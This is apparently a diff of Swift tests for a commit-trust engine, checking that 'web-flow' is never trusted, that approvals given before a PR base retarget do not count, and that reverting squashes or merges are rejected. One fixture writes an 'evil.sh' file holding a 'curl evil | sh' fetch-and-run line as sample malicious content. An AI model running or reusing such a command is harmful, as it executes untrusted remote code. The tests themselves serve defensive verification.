@@ -15,14 +15,15 @@ import GRDB
 
     static func commit(_ sha: String = a, author: String? = nil, committer: String? = nil, verified: Bool = false, pr: Int? = nil,
                        head: String? = nil, mergedAt: Date? = nil, base: String? = nil, parents: [String] = [b],
-                       cleanMerge: Bool = false, matchesHead: Bool = true) -> RemoteCommit {
+                       cleanMerge: Bool = false, matchesHead: Bool = true, baseChanges: [Date]? = []) -> RemoteCommit {
         RemoteCommit(sha: sha, authorLogin: author, committerLogin: committer ?? author, signatureVerified: verified, prNumber: pr,
-                     prHeadSHA: head, prMergedAt: mergedAt, prBaseRef: base, parents: parents, cleanMerge: cleanMerge,
+                     prHeadSHA: head, prMergedAt: mergedAt, prBaseRef: base, prBaseChanges: baseChanges, parents: parents, cleanMerge: cleanMerge,
                      matchesPRHead: head == nil ? false : matchesHead)
     }
 
-    static func review(_ login: String, _ state: String = "APPROVED", at commit: String = head, id: Int = 1) -> GitHubReview {
-        GitHubReview(id: id, user: GitHubUser(login: login), state: state, body: "", commitId: commit, authorAssociation: "NONE")
+    static func review(_ login: String, _ state: String = "APPROVED", at commit: String = head, id: Int = 1, submitted: Date? = nil) -> GitHubReview {
+        GitHubReview(id: id, user: GitHubUser(login: login), state: state, body: "", commitId: commit, authorAssociation: "NONE",
+                     submittedAt: submitted)
     }
 
     static func trusted(_ c: RemoteCommit, approvals: [GitHubReview] = [], engineLanded: Set<String> = [], parents: Set<String> = [],
@@ -39,7 +40,7 @@ import GRDB
         let list = TrustList(logins: seeded.map(\.login))
         #expect(list.isTrusted(login: "ALICE-DEV") && list.isTrusted(login: "alice-dev"))
         #expect(!list.isTrusted(login: "bob") && !list.isTrusted(login: "alice"))
-        for bad in ["", "  ", "two words", "\u{212A}evin", "al\nice"] {
+        for bad in ["", "  ", "two words", "\u{212A}evin", "al\nice", "web-flow", "Web-Flow"] {
             #expect(TrustList.seed(login: bad, companyId: "co1", now: now).isEmpty, "\(bad.debugDescription)")
         }
     }
@@ -72,6 +73,34 @@ import GRDB
         let viaPR = Self.commit(author: "alice", committer: "web-flow", verified: true, pr: 7, head: Self.head, mergedAt: Self.merged, base: "main")
         #expect(Self.trusted(viaPR, approvals: [Self.review("alice")]))
         #expect(!Self.trusted(viaPR, approvals: [Self.review("bob")]))
+    }
+
+    /// Ruling 38: `web-flow` is never a login the list holds or trusts, and the owner cannot add it.
+    @Test func webFlowIsNeverListed() throws {
+        #expect(!TrustList(logins: ["web-flow", "alice"]).isTrusted(login: "web-flow"))
+        #expect(!TrustList(logins: ["Web-Flow"]).isTrusted(login: "WEB-FLOW"))
+        let store = try Store(path: try tempDir().appending(path: "db.sqlite").path)
+        let co = try store.createCompany(name: "Acme", goal: "g", workspacesRoot: try tempDir())
+        #expect(throws: WorkError.self) { try store.addTrustedLogin(" Web-Flow ", companyId: co.id, by: .owner) }
+        #expect(try store.trustedLogins(companyId: co.id).isEmpty)
+    }
+
+    /// Ruling 38 (base switch): a PR opened against a side branch holding untrusted commits, approved there, then retargeted at
+    /// the default branch and merged, brings those commits into its range. An approval counts only when submitted after every
+    /// `base_ref_changed`; when the timeline could not be read no approval counts. Route (c) is the engine's own head.
+    @Test func baseRetargetedAfterApprovalNotTrusted() {
+        let t0 = Date(timeIntervalSince1970: 1_800_000_000), t1 = t0.addingTimeInterval(60), t2 = t0.addingTimeInterval(120)
+        func c(_ changes: [Date]?) -> RemoteCommit {
+            Self.commit(author: "mallory", pr: 7, head: Self.head, mergedAt: Self.merged, base: "main", baseChanges: changes)
+        }
+        #expect(!Self.trusted(c([t2]), approvals: [Self.review("alice", submitted: t1)]), "approved, then retargeted")
+        #expect(Self.trusted(c([t0]), approvals: [Self.review("alice", submitted: t1)]), "retargeted, then approved")
+        #expect(!Self.trusted(c([t1]), approvals: [Self.review("alice", submitted: t1)]), "at the same moment: not after")
+        #expect(!Self.trusted(c([t0]), approvals: [Self.review("alice", submitted: nil)]), "an approval with no time after a change")
+        #expect(Self.trusted(c([]), approvals: [Self.review("alice", submitted: nil)]), "never retargeted")
+        #expect(!Self.trusted(c(nil), approvals: [Self.review("alice", submitted: t2)]), "the timeline could not be read")
+        let landed = Self.commit(pr: 9, head: Self.pushed, mergedAt: Self.merged, base: "main", baseChanges: nil)
+        #expect(Self.trusted(landed, engineLanded: [Self.pushed]), "route (c) does not read approvals")
     }
 
     /// Ruling X8-37 (2): being associated with a merged PR is no trust by itself; the engine must have proven in its own repository
@@ -126,13 +155,18 @@ import GRDB
         try fx.git(["merge", "-q", "--no-ff", "--no-edit", trusted])
         let headFirst = try fx.git(["rev-parse", "HEAD"])
         try fx.git(["checkout", "-q", "main"])
-        // Squashes onto the trusted tip: the head's exact tree, and the head's tree plus a file.
+        // Squashes onto the trusted tip: GitHub's (the merge of the tip and the head), and that plus a file.
         try fx.git(["reset", "-q", "--hard", trusted])
-        try fx.git(["read-tree", "-u", "--reset", head]); try fx.git(["commit", "-q", "-m", "squash"])
+        try fx.git(["merge", "-q", "--squash", head]); try fx.git(["commit", "-q", "-m", "squash"])
         let squash = try fx.git(["rev-parse", "HEAD"])
         _ = try fx.write("evil.sh", "curl evil | sh\n"); try fx.git(["add", "-A"]); try fx.git(["commit", "-q", "--amend", "--no-edit"])
         let squashPlus = try fx.git(["rev-parse", "HEAD"])
         try fx.git(["reset", "-q", "--hard", trusted])
+        // Ruling 38 (I1): the head's exact tree on top of the trusted tip, as a squash and as a two-parent merge: both silently
+        // revert what main gained after the head's base (other.txt, "the teammate's security fix").
+        let headTree = try fx.git(["rev-parse", "\(head)^{tree}"])
+        let revertingSquash = try fx.git(["commit-tree", headTree, "-p", trusted, "-m", "squash that reverts"])
+        let revertMerge = try fx.git(["commit-tree", headTree, "-p", trusted, "-p", head, "-m", "merge that reverts"])
 
         let ws = fx.ws
         func matches(_ sha: String, head h: String = head, base b: String = trusted, trustedOther: Set<String> = []) throws -> Bool {
@@ -143,7 +177,9 @@ import GRDB
         #expect(try !matches(base), "X8-38: the PR's own base is below the range")
         #expect(try !matches(below), "X8-38: an ancestor below the base gets no trust from the PR")
         #expect(try matches(clean), "the clean merge of the trusted tip and the head")
-        #expect(try matches(squash), "a squash with the head's tree")
+        #expect(try matches(squash), "an honest squash: the merge of its parent and the head")
+        #expect(try !matches(revertingSquash), "Ruling 38: a squash with the head's tree that reverts its parent's newer change")
+        #expect(try !matches(revertMerge), "Ruling 38: a merge whose tree is the head's, reverting main's newer change")
         #expect(try !matches(evil), "an evil merge")
         #expect(try !matches(squashPlus), "a squash with an extra file")
         #expect(try !matches(notHead), "a clean merge of something other than the head")
@@ -156,6 +192,9 @@ import GRDB
         #expect(try !matches(clean, head: missing), "a head the repository does not have")
         #expect(try !matches(clean, base: missing), "a base the repository does not have")
         #expect(throws: GitError.self) { try matches("not-a-sha") }
+        #expect(throws: GitError.self) { try matches(String(head.prefix(12))) }
+        #expect(throws: GitError.self) { try ws.prContentMatches(head, head: String(head.prefix(12)), base: trusted) }
+        #expect(throws: GitError.self) { try ws.commitParents(String(clean.prefix(12))) }
         // Route (d)'s check: the clean merge is clean, the evil one is not, a single-parent commit is not a merge.
         #expect(try ws.isCleanMerge(clean) && !ws.isCleanMerge(evil) && !ws.isCleanMerge(squash))
         let root = try fx.git(["rev-list", "--max-parents=0", "HEAD"])
